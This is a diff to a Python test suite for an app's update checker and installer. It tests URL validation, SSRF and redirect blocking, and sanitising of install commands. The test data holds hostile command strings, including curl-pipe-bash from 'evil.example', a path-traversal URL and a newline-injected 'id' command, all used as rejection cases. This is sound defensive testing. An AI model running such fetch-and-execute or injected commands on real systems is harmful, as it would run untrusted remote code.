@@ -3,8 +3,8 @@
 Covers:
   - P1-4 & P2 (`context_eval.app_update`): exact hostname validation, HTTPS-only
     redirect blocking (incl. scheme downgrade & remote->loopback SSRF),
-    `http.client.HTTPException` resilience, hardened `_sanitize_release_url` /
-    `_sanitize_install_command`, cache re-sanitization in `_build_response`, and
+    `http.client.HTTPException` resilience, hardened `_sanitize_release_url`,
+    read-only CLI review commands, cache re-sanitization in `_build_response`, and
     strict version validation in `dismiss_app_update`.
   - P1-5a (`context_hub.upgrade`): `CFBundleIdentifier` + embedded entitlements
     verification in `_install_macos_dmg`, plus pre-mutation DMG/MV3 staging &
@@ -323,7 +323,8 @@ def test_app_update_sanitizers_cache_resanitize_and_dismiss_version_validation(
         == "https://github.com/rawmemory/raw-memory/releases/tag/v0.5.0-beta.9"
     )
 
-    # 2. _sanitize_install_command rejects traversal, extra curl flags, newlines, bad hosts/shells
+    # 2. Even previously accepted installer URLs must not supply commands to the UI.
+    assert app_update.DEFAULT_INSTALL_COMMAND == "raw-memory upgrade --check"
     for bad_cmd in (
         "curl -fsSL https://rawmemory.app/../evil | bash",
         "curl -fsSL https://rawmemory.app/./install | bash",
@@ -333,17 +334,20 @@ def test_app_update_sanitizers_cache_resanitize_and_dismiss_version_validation(
         "curl -fsSL https://rawmemory.app/install | bash\nid",
         "curl -fsSL https://rawmemory.app/install | sh",
         "curl -fsSL https://evil.example/install | bash",
+        "curl -fsSL https://rawmemory.app/install | bash",
+        "curl -fsSL https://rawmemory.app/install-beta.sh | bash",
     ):
-        assert app_update._sanitize_install_command(bad_cmd) == app_update.DEFAULT_INSTALL_COMMAND
-
-    assert (
-        app_update._sanitize_install_command("curl -fsSL https://rawmemory.app/install | bash")
-        == "curl -fsSL https://rawmemory.app/install | bash"
-    )
-    assert (
-        app_update._sanitize_install_command("curl -fsSL https://rawmemory.app/install-beta.sh | bash")
-        == "curl -fsSL https://rawmemory.app/install-beta.sh | bash"
-    )
+        raw = {
+            "release_tag": "v0.5.0-beta.10",
+            "latest_version": "v0.5.0-beta.10",
+            "one_line_install": bad_cmd,
+            "install_command": bad_cmd,
+        }
+        parsed = app_update._extract_from_manifest(raw)
+        assert parsed and parsed["install_command"] == app_update.DEFAULT_INSTALL_COMMAND
+        cached = app_update._build_response("0.5.0b9", raw)
+        assert cached["install_channel"] == "cli" and cached["update_available"]
+        assert cached["install_command"] == app_update.DEFAULT_INSTALL_COMMAND
 
     # 3. _build_response re-sanitizes poisoned fields loaded from disk cache
     app_update._write_cache_atomic(
@@ -382,6 +386,15 @@ def test_app_update_sanitizers_cache_resanitize_and_dismiss_version_validation(
     assert d_ok["dismissed"] is True
     assert d_ok["dismissed_version"] == "v0.5.0-beta.9"
     assert app_update._read_cache(tmp_path)["dismissed_version"] == "v0.5.0-beta.9"
+
+
+def test_corrupt_cache_time_does_not_break_update_check(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    monkeypatch.delenv("RAWMEMORY_UPDATE_CHECK_DISABLED", raising=False)
+    monkeypatch.setattr(app_update, "_fetch_remote_release_info", lambda **kw: None)
+    for stamp in ({"invalid": 1}, "unknown", float("inf")):
+        app_update._write_cache_atomic(tmp_path, {"checked_at_ms": stamp, "latest_version": "v0.5.0-beta.10"})
+        result = app_update.check_app_update(tmp_path, "0.5.0b9", manifest_url="http://127.0.0.1/")
+        assert result["offline"] and not result["checked"] and result["checked_at_ms"] == 0
 
 
 # ---------------------------------------------------------------------------
@@ -772,11 +785,17 @@ def test_install_beta_base_url_validation_and_https_curl_flags(tmp_path: Path) -
         p.write_text("#!/bin/bash\nset -eu\n" + body + "\n", encoding="utf-8")
         p.chmod(0o755)
 
-    # 3a. uv bootstrap downloads use HTTPS + TLS 1.2+
+    # 3a. Only remove the two absolute host-specific lookups. Keep installer pins
+    # intact and use the empty fixture HOME and restricted PATH to force bootstrap.
+    isolated = tmp_path / "test-installer"
+    code = INSTALL_SCRIPT.read_text(encoding="utf-8")
+    lookups = '"/opt/homebrew/bin/uv" "/usr/local/bin/uv"'
+    assert lookups in code
+    isolated.write_text(code.replace(lookups, ""), encoding="utf-8")
     res_uv = subprocess.run(
         [
             "bash",
-            str(INSTALL_SCRIPT),
+            str(isolated),
             "--no-launch",
             "--data-dir",
             str(tmp_path / "data"),
@@ -797,9 +816,11 @@ def test_install_beta_base_url_validation_and_https_curl_flags(tmp_path: Path) -
     )
     assert res_uv.returncode != 0
     uv_calls = curl_log.read_text(encoding="utf-8").splitlines()
-    assert len(uv_calls) >= 2
+    assert len(uv_calls) == 1
+    assert "https://files.pythonhosted.org/packages/" in uv_calls[0]
+    assert uv_calls[0].endswith("_arm64.whl")
     for line in uv_calls:
-        assert "--proto =https" in line and "--proto-redir =https" in line and "--tlsv1.2" in line
+        assert line.startswith("-q --proto =https --proto-redir =https --tlsv1.2 ")
 
     # 3b. Release asset + .sha256 downloads use HTTPS + TLS 1.2+
     curl_log.unlink()
@@ -841,7 +862,7 @@ def test_install_beta_base_url_validation_and_https_curl_flags(tmp_path: Path) -
     asset_calls = curl_log.read_text(encoding="utf-8").splitlines()
     assert len(asset_calls) == 2  # wheel + wheel.sha256
     for line in asset_calls:
-        assert "--proto =https" in line and "--proto-redir =https" in line and "--tlsv1.2" in line
+        assert line.startswith("-q --proto =https --proto-redir =https --tlsv1.2 ")
 
 
 def test_install_beta_local_dir_before_tag_preserves_manifest_mv3_filename(tmp_path: Path) -> None:
@@ -888,6 +909,8 @@ def _make_installer_harness(tmp_path: Path) -> Path:
         p.write_text("#!/bin/bash\nset -eu\n" + body + "\n", encoding="utf-8")
         p.chmod(0o755)
 
+    # An explicit local fixture must never reach the caller's PyPI mirrors.
+    _tool("curl", 'echo "offline fixture" >&2; exit 22')
     _tool("uname", 'if [ "$1" = "-s" ]; then echo Darwin; else echo arm64; fi')
     _tool(
         "uv",
